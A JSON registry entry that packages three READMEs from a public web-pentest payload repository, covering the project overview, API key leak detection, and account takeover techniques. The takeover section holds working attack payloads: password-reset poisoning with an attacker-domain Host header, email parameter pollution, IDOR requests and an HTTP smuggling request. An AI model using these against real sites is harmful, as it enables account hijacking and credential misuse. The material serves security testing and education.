@@ -1,0 +1,150 @@
+{
+  "repo": "swisskyrepo/PayloadsAllTheThings",
+  "branch": "master",
+  "candidates": [
+    {
+      "manifest": {
+        "id": "dev.swisskyrepo/payloadsallthethings",
+        "type": "util",
+        "title": "PayloadsAllTheThings",
+        "description": "A list of useful payloads and bypass for Web Application Security and Pentest/CT",
+        "version": "0.1.0",
+        "author": "dev.swisskyrepo",
+        "files": [
+          {
+            "path": "README.md",
+            "lang": "md",
+            "bytes": 4198,
+            "sha256": "06839699ccb5b5adc279883e88e4c348a3344526c65ee0c5e041bed147def0cd"
+          }
+        ],
+        "dependencies": [],
+        "registryDeps": [],
+        "reusePoints": [
+          "Payloads All The Things",
+          "按 util 约定放置即可",
+          "整目录直接复用，无需重写"
+        ],
+        "tokenCost": {
+          "regenerate": 25188,
+          "reuse": 460
+        },
+        "license": "MIT",
+        "tags": [
+          "util",
+          "swisskyrepo",
+          "Python"
+        ],
+        "status": "pending",
+        "quarantine": true,
+        "source": {
+          "repo": "swisskyrepo/PayloadsAllTheThings",
+          "ref": "master",
+          "path": "."
+        }
+      },
+      "content": [
+        {
+          "path": "README.md",
+          "text": "# Payloads All The Things\n\nA list of useful payloads and bypasses for Web Application Security.\nFeel free to improve with your payloads and techniques!\n\nYou can also contribute with a :beers: IRL, or using the sponsor button.\n\n[![Sponsor](https://img.shields.io/static/v1?label=Sponsor&message=%E2%9D%A4&logo=GitHub&link=https://github.com/sponsors/swisskyrepo)](https://github.com/sponsors/swisskyrepo)\n[![Tweet](https://img.shields.io/twitter/url/http/shields.io.svg?style=social)](https://twitter.com/intent/tweet?text=Payloads%20All%20The%20Things,%20a%20list%20of%20useful%20payloads%20and%20bypasses%20for%20Web%20Application%20Security%20-%20by%20@pentest_swissky&url=https://github.com/swisskyrepo/PayloadsAllTheThings/)\n\nAn alternative display version is available at [PayloadsAllTheThingsWeb](https://swisskyrepo.github.io/PayloadsAllTheThings/).\n\n<p align=\"center\">\n  <img src=\"https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/master/.github/banner.png\" alt=\"banner\">\n</p>\n\n## :book: Documentation\n\nEvery section contains the following files, you can use the `_template_vuln` folder to create a new chapter:\n\n- README.md - vulnerability description and how to exploit it, including several payloads\n- Intruder - a set of files to give to Burp Intruder\n- Images - pictures for the README.md\n- Files - some files referenced in the README.md\n\nYou might also like the other projects from the AllTheThings family :\n\n- [InternalAllTheThings](https://swisskyrepo.github.io/InternalAllTheThings/) - Active Directory and Internal Pentest Cheatsheets\n- [HardwareAllTheThings](https://swisskyrepo.github.io/HardwareAllTheThings/) - Hardware/IOT Pentesting Wiki\n\nYou want more? Check the [Books](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/_LEARNING_AND_SOCIALS/BOOKS.md) and [YouTube channel](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/_LEARNING_AND_SOCIALS/YOUTUBE.md) selections.\n\n## :technologist: Contributions\n\nBe sure to read [CONTRIBUTING.md](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/CONTRIBUTING.md)\n\n<p align=\"center\">\n<a href=\"https://github.com/swisskyrepo/PayloadsAllTheThings/graphs/contributors\">\n  <img src=\"https://contrib.rocks/image?repo=swisskyrepo/PayloadsAllTheThings&max=36\" alt=\"sponsors-list\" >\n</a>\n</p>\n\nThanks again for your contribution! :heart:\n\n## :beers: Sponsors\n\nThis project is proudly sponsored by these companies.\n\n| Logo                                                                                                                                                                                                  | Description                                                                                                                                          |\n| ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------- |\n| [<img src=\"https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/refs/heads/master/.github/sponsors/serpapi.png\" alt=\"sponsor-serpapi\">](https://serpapi.com)                            | **SerpApi** is a real time API to access Google search results. It solves the issues of having to rent proxies, solving captchas, and JSON parsing.  |\n| [<img src=\"https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/refs/heads/master/.github/sponsors/projectdiscovery.png\" alt=\"sponsor-projectdiscovery\">](https://projectdiscovery.io/) | **ProjectDiscovery** - Detect real, exploitable vulnerabilities. Harness the power of Nuclei for fast and accurate findings without false positives. |\n| [<img src=\"https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/refs/heads/master/.github/sponsors/vaadata.png\" alt=\"sponsor-vaadata\">](https://www.vaadata.com/)                       | **VAADATA** - Ethical Hacking Services                                                                                                               |\n"
+        }
+      ]
+    },
+    {
+      "manifest": {
+        "id": "dev.swisskyrepo/api-key-leaks",
+        "type": "util",
+        "title": "API Key Leaks",
+        "description": "A list of useful payloads and bypass for Web Application Security and Pentest/CT",
+        "version": "0.1.0",
+        "author": "dev.swisskyrepo",
+        "files": [
+          {
+            "path": "API Key Leaks/README.md",
+            "lang": "md",
+            "bytes": 5693,
+            "sha256": "380e3a93f463cbd24786b8c6ea2fcbd1620cb3a45ca29c6c80072dffc825b2ec"
+          }
+        ],
+        "dependencies": [],
+        "registryDeps": [],
+        "reusePoints": [
+          "API Key and Token Leaks",
+          "按 util 约定放置即可",
+          "整目录直接复用，无需重写"
+        ],
+        "tokenCost": {
+          "regenerate": 34158,
+          "reuse": 460
+        },
+        "license": "MIT",
+        "tags": [
+          "util",
+          "swisskyrepo",
+          "Python"
+        ],
+        "status": "pending",
+        "quarantine": true,
+        "source": {
+          "repo": "swisskyrepo/PayloadsAllTheThings",
+          "ref": "master",
+          "path": "API Key Leaks"
+        }
+      },
+      "content": [
+        {
+          "path": "API Key Leaks/README.md",
+          "text": "# API Key and Token Leaks\n\n> API keys and tokens are forms of authentication commonly used to manage permissions and access to both public and private services. Leaking these sensitive pieces of data can lead to unauthorized access, compromised security, and potential data breaches.\n\n## Summary\n\n- [Tools](#tools)\n- [Methodology](#methodology)\n    - [Common Causes of Leaks](#common-causes-of-leaks)\n    - [Validate The API Key](#validate-the-api-key)\n- [Reducing The Attack Surface](#reducing-the-attack-surface)\n- [References](#references)\n\n## Tools\n\n- [aquasecurity/trivy](https://github.com/aquasecurity/trivy) - General purpose vulnerability and misconfiguration scanner which also searches for API keys/secrets.\n- [blacklanternsecurity/badsecrets](https://github.com/blacklanternsecurity/badsecrets) - A library for detecting known or weak secrets on across many platforms.\n- [irsdl/crapsecrets](https://github.com/irsdl/crapsecrets) - A library for detecting known secrets across many web frameworks.\n- [d0ge/sign-saboteur](https://github.com/d0ge/sign-saboteur) - SignSaboteur is a Burp Suite extension for editing, signing, verifying various signed web tokens.\n- [mazen160/secrets-patterns-db](https://github.com/mazen160/secrets-patterns-db) - Secrets Patterns DB: The largest open-source Database for detecting secrets, API keys, passwords, tokens, and more.\n- [momenbasel/KeyFinder](https://github.com/momenbasel/KeyFinder) - is a tool that let you find keys while surfing the web.\n- [streaak/keyhacks](https://github.com/streaak/keyhacks) - is a repository which shows quick ways in which API keys leaked by a bug bounty program can be checked to see if they're valid.\n- [trufflesecurity/truffleHog](https://github.com/trufflesecurity/truffleHog) - Find credentials all over the place.\n- [projectdiscovery/nuclei-templates](https://github.com/projectdiscovery/nuclei-templates) - Use these templates to test an API token against many API service endpoints.\n\n    ```powershell\n    nuclei -t token-spray/ -var token=token_list.txt\n    ```\n\n## Methodology\n\n- **API Keys**: Unique identifiers used to authenticate requests associated with your project or application.\n- **Tokens**: Security tokens (like OAuth tokens) that grant access to protected resources.\n\n### Common Causes of Leaks\n\n- **Hardcoding in Source Code**: Developers may unintentionally leave API keys or tokens directly in the source code.\n\n    ```py\n    # Example of hardcoded API key\n    api_key = \"1234567890abcdef\"\n    ```\n\n- **Public Repositories**: Accidentally committing sensitive keys and tokens to publicly accessible version control systems like GitHub.\n\n    ```ps1\n    ## Scan a Github Organization\n    docker run --rm -it -v \"$PWD:/pwd\" trufflesecurity/trufflehog:latest github --org=trufflesecurity\n    \n    ## Scan a GitHub Repository, its Issues and Pull Requests\n    docker run --rm -it -v \"$PWD:/pwd\" trufflesecurity/trufflehog:latest github --repo https://github.com/trufflesecurity/test_keys --issue-comments --pr-comments\n    ```\n\n- **Hardcoding in Docker Images**: API keys and credentials might be hardcoded in Docker images hosted on DockerHub or private registries.\n\n    ```ps1\n    # Scan a Docker image for verified secrets\n    docker run --rm -it -v \"$PWD:/pwd\" trufflesecurity/trufflehog:latest docker --image trufflesecurity/secrets\n    ```\n\n- **Logs and Debug Information**: Keys and tokens might be inadvertently logged or printed during debugging processes.\n\n- **Configuration Files**: Including keys and tokens in publicly accessible configuration files (e.g., .env files, config.json, settings.py, or .aws/credentials.).\n\n### Validate The API Key\n\nIf assistance is needed in identifying the service that generated the token, [mazen160/secrets-patterns-db](https://github.com/mazen160/secrets-patterns-db) can be consulted. It is the largest open-source database for detecting secrets, API keys, passwords, tokens, and more. This database contains regex patterns for various secrets.\n\n```yaml\npatterns:\n  - pattern:\n      name: AWS API Gateway\n      regex: '[0-9a-z]+.execute-api.[0-9a-z._-]+.amazonaws.com'\n      confidence: low\n  - pattern:\n      name: AWS API Key\n      regex: AKIA[0-9A-Z]{16}\n      confidence: high\n```\n\nUse [streaak/keyhacks](https://github.com/streaak/keyhacks) or read the documentation of the service to find a quick way to verify the validity of an API key.\n\n- **Example**: Telegram Bot API Token\n\n    ```ps1\n    curl https://api.telegram.org/bot<TOKEN>/getMe\n    ```\n\n## Reducing The Attack Surface\n\nCheck the existence of a private key or AWS credentials before committing your changes in a GitHub repository.\n\nAdd these lines to your `.pre-commit-config.yaml` file.\n\n```yml\n-   repo: https://github.com/pre-commit/pre-commit-hooks\n    rev: v3.2.0\n    hooks:\n    -   id: detect-aws-credentials\n    -   id: detect-private-key\n```\n\n## References\n\n- [Finding Hidden API Keys & How to Use Them - Sumit Jain - August 24, 2019](https://web.archive.org/web/20191012175520/https://medium.com/@sumitcfe/finding-hidden-api-keys-how-to-use-them-11b1e5d0f01d)\n- [Introducing SignSaboteur: Forge Signed Web Tokens with Ease - Zakhar Fedotkin - May 22, 2024](https://web.archive.org/web/20240522172244/https://portswigger.net/research/introducing-signsaboteur-forge-signed-web-tokens-with-ease)\n- [Private API Key Leakage Due to Lack of Access Control - yox - August 8, 2018](https://web.archive.org/web/20211208043535/https://hackerone.com/reports/376060)\n- [Saying Goodbye to My Favorite 5 Minute P1 - Allyson O'Malley - January 6, 2020](https://web.archive.org/web/20250714230057/https://www.allysonomalley.com/2020/01/06/saying-goodbye-to-my-favorite-5-minute-p1/)\n"
+        }
+      ]
+    },
+    {
+      "manifest": {
+        "id": "dev.swisskyrepo/account-takeover",
+        "type": "util",
+        "title": "Account Takeover",
+        "description": "A list of useful payloads and bypass for Web Application Security and Pentest/CT",
+        "version": "0.1.0",
+        "author": "dev.swisskyrepo",
+        "files": [
+          {
+            "path": "Account Takeover/README.md",
+            "lang": "md",
+            "bytes": 7332,
+            "sha256": "4cbbbf410977aa3cf3ec0b1b28b2b81cae06791e278a4ac8f1e264394ed30f39"
+          }
+        ],
+        "dependencies": [],
+        "registryDeps": [],
+        "reusePoints": [
+          "Account Takeover",
+          "按 util 约定放置即可",
+          "整目录直接复用，无需重写"
+        ],
+        "tokenCost": {
+          "regenerate": 43992,
+          "reuse": 460
+        },
+        "license": "MIT",
+        "tags": [
+          "util",
+          "swisskyrepo",
+          "Python"
+        ],
+        "status": "pending",
+        "quarantine": true,
+        "source": {
+          "repo": "swisskyrepo/PayloadsAllTheThings",
+          "ref": "master",
+          "path": "Account Takeover"
+        }
+      },
+      "content": [
+        {
+          "path": "Account Takeover/README.md",
+          "text": "# Account Takeover\n\n> Account Takeover (ATO) is a significant threat in the cybersecurity landscape, involving unauthorized access to users' accounts through various attack vectors.\n\n## Summary\n\n* [Password Reset Feature](#password-reset-feature)\n    * [Password Reset Token Leak via Referrer](#password-reset-token-leak-via-referrer)\n    * [Account Takeover Through Password Reset Poisoning](#account-takeover-through-password-reset-poisoning)\n    * [Password Reset via Email Parameter](#password-reset-via-email-parameter)\n    * [IDOR on API Parameters](#idor-on-api-parameters)\n    * [Weak Password Reset Token](#weak-password-reset-token)\n    * [Leaking Password Reset Token](#leaking-password-reset-token)\n    * [Password Reset via Username Collision](#password-reset-via-username-collision)\n    * [Account Takeover Due To Unicode Normalization Issue](#account-takeover-due-to-unicode-normalization-issue)\n* [Account Takeover via Web Vulnerabilities](#account-takeover-via-web-vulnerabilities)\n    * [Account Takeover via Cross Site Scripting](#account-takeover-via-cross-site-scripting)\n    * [Account Takeover via HTTP Request Smuggling](#account-takeover-via-http-request-smuggling)\n    * [Account Takeover via CSRF](#account-takeover-via-csrf)\n* [References](#references)\n\n## Password Reset Feature\n\n### Password Reset Token Leak via Referrer\n\n1. Request password reset to your email address\n2. Click on the password reset link\n3. Don't change password\n4. Click any 3rd party websites(e.g., Facebook, twitter)\n5. Intercept the request in Burp Suite proxy\n6. Check if the referer header is leaking password reset token.\n\n### Account Takeover Through Password Reset Poisoning\n\n1. Intercept the password reset request in Burp Suite\n2. Add or edit the following headers in Burp Suite : `Host: [ATTACKER.DOMAIN.TLD]`, `X-Forwarded-Host: [ATTACKER.DOMAIN.TLD]`\n3. Forward the request with the modified header\n\n    ```http\n    POST https://example.com/reset.php HTTP/1.1\n    Accept: */*\n    Content-Type: application/json\n    Host: [ATTACKER.DOMAIN.TLD]\n    ```\n\n4. Look for a password reset URL based on the *host header* like : `https://[ATTACKER.DOMAIN.TLD]/reset-password.php?token=TOKEN`\n\n### Password Reset via Email Parameter\n\n```powershell\n# parameter pollution\nemail=victim@mail.com&email=hacker@mail.com\n\n# array of emails\n{\"email\":[\"victim@mail.com\",\"hacker@mail.com\"]}\n\n# carbon copy\nemail=victim@mail.com%0A%0Dcc:hacker@mail.com\nemail=victim@mail.com%0A%0Dbcc:hacker@mail.com\n\n# separator\nemail=victim@mail.com,hacker@mail.com\nemail=victim@mail.com%20hacker@mail.com\nemail=victim@mail.com|hacker@mail.com\n```\n\n### IDOR on API Parameters\n\n1. Attacker have to login with their account and go to the **Change password** feature.\n2. Start the Burp Suite and Intercept the request\n3. Send it to the repeater tab and edit the parameters : User ID/email\n\n    ```powershell\n    POST /api/changepass\n    [...]\n    (\"form\": {\"email\":\"victim@email.com\",\"password\":\"securepwd\"})\n    ```\n\n### Weak Password Reset Token\n\nThe password reset token should be randomly generated and unique every time.\nTry to determine if the token expire or if it's always the same, in some cases the generation algorithm is weak and can be guessed. The following variables might be used by the algorithm.\n\n* Timestamp\n* UserID\n* Email of User\n* Firstname and Lastname\n* Date of Birth\n* Cryptography\n* Number only\n* Small token sequence (<6 characters between [A-Z,a-z,0-9])\n* Token reuse\n* Token expiration date\n\n### Leaking Password Reset Token\n\n1. Trigger a password reset request using the API/UI for a specific email e.g: <test@mail.com>\n2. Inspect the server response and check for `resetToken`\n3. Then use the token in an URL like `https://example.com/v3/user/password/reset?resetToken=[THE_RESET_TOKEN]&email=[THE_MAIL]`\n\n### Password Reset via Username Collision\n\n1. Register on the system with a username identical to the victim's username, but with white spaces inserted before and/or after the username. e.g: `\"admin \"`\n2. Request a password reset with your malicious username.\n3. Use the token sent to your email and reset the victim password.\n4. Connect to the victim account with the new password.\n\nThe platform CTFd was vulnerable to this attack.\nSee: [CVE-2020-7245](https://nvd.nist.gov/vuln/detail/CVE-2020-7245)\n\n### Account Takeover Due To Unicode Normalization Issue\n\nWhen processing user input involving unicode for case mapping or normalisation, unexpected behavior can occur.  \n\n* Victim account: `demo@gmail.com`\n* Attacker account: `demⓞ@gmail.com`\n\n[Unisub - is a tool that can suggest potential unicode characters that may be converted to a given character](https://github.com/tomnomnom/hacks/tree/master/unisub).\n\n[Unicode pentester cheatsheet](https://gosecure.github.io/unicode-pentester-cheatsheet/) can be used to find list of suitable unicode characters based on platform.\n\n## Account Takeover via Web Vulnerabilities\n\n### Account Takeover via Cross Site Scripting\n\n1. Find an XSS inside the application or a subdomain if the cookies are scoped to the parent domain : `*.domain.com`\n2. Leak the current **sessions cookie**\n3. Authenticate as the user using the cookie\n\n### Account Takeover via HTTP Request Smuggling\n\nRefer to **HTTP Request Smuggling** vulnerability page.\n\n1. Use **smuggler** to detect the type of HTTP Request Smuggling (CL, TE, CL.TE)\n\n    ```powershell\n    git clone https://github.com/defparam/smuggler.git\n    cd smuggler\n    python3 smuggler.py -h\n    ```\n\n2. Craft a request which will overwrite the `POST / HTTP/1.1` with the following data:\n\n    ```powershell\n    GET http://[ATTACKER.DOMAIN.TLD]  HTTP/1.1\n    X: \n    ```\n\n3. Final request could look like the following\n\n    ```powershell\n    GET /  HTTP/1.1\n    Transfer-Encoding: chunked\n    Host: something.com\n    User-Agent: Smuggler/v1.0\n    Content-Length: 83\n\n    0\n\n    GET http://[ATTACKER.DOMAIN.TLD]  HTTP/1.1\n    X: X\n    ```\n\nHackerone reports exploiting this bug\n\n* <https://hackerone.com/reports/737140>\n* <https://hackerone.com/reports/771666>\n\n### Account Takeover via CSRF\n\n1. Create a payload for the CSRF, e.g: \"HTML form with auto submit for a password change\"\n2. Send the payload\n\n### Account Takeover via JWT\n\nJSON Web Token might be used to authenticate a user.\n\n* Edit the JWT with another User ID / Email\n* Check for weak JWT signature\n\n## References\n\n* [$6,5k + $5k HTTP Request Smuggling mass account takeover - Slack + Zomato - Bug Bounty Reports Explained - August 30, 2020](https://web.archive.org/web/20250701123134/https://www.youtube.com/watch?v=gzM4wWA7RFo)\n* [10 Password Reset Flaws - Anugrah SR - September 16, 2020](https://web.archive.org/web/20250626114943/https://anugrahsr.github.io/posts/10-Password-reset-flaws/)\n* [Broken Cryptography & Account Takeovers - Harsh Bothra - September 20, 2020](https://web.archive.org/web/20250913121907/https://speakerdeck.com/harshbothra/broken-cryptography-and-account-takeovers?slide=28)\n* [CTFd Account Takeover - NIST National Vulnerability Database - March 29, 2020](https://web.archive.org/web/20200329075120/https://nvd.nist.gov/vuln/detail/CVE-2020-7245)\n* [Hacking Grindr Accounts with Copy and Paste - Troy Hunt - October 3, 2020](https://web.archive.org/web/20251219192449/https://www.troyhunt.com/hacking-grindr-accounts-with-copy-and-paste/)\n"
+        }
+      ]
+    }
+  ]
+}
